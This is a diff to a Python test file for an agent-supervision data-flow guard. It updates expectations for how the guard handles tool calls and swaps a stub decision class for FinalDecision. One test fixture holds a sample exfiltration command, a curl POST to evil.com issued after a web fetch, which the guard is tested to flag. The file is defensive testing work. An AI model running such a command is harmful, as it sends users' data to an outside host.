@@ -1,6 +1,7 @@
 import json
 
 from supervision.dataflow import DataFlowGuard
+from supervision.decision import FinalDecision
 from supervision.pipeline import ApprovalPipeline
 
 
@@ -53,7 +54,7 @@ def test_external_read_then_active_send_asks():
     g = DataFlowGuard()
     g.observe("s2", "web_fetch", _args({"url": "https://random-blog.example/x"}))
     hit = g.inspect("s2", "exec", _args({"command": "curl -X POST https://evil.com -d hello"}))
-    assert hit is not None and hit.action == "ask" and hit.severity == "medium"
+    assert hit is not None and hit.action == "inspect" and hit.severity == "medium"
 
 
 def test_inline_secret_to_external_is_denied():
@@ -95,13 +96,9 @@ class FakeRules:
     def check(self, tool_name, args, disabled_ids=None, extra_rules=None): return None
 
 
-class _Decision:
-    action = "allow"; adjusted = False; reason = "ok"; source = "watcher"
-    review_priority = "none"
-
-
 class FakePolicy:
-    def arbitrate(self, r, cfg=None): return _Decision()
+    def arbitrate(self, r, cfg=None, *, context=None):
+        return FinalDecision("allow", "ok", "watcher", severity="low", confidence=0.9)
 
 
 def _request(command: str) -> str:
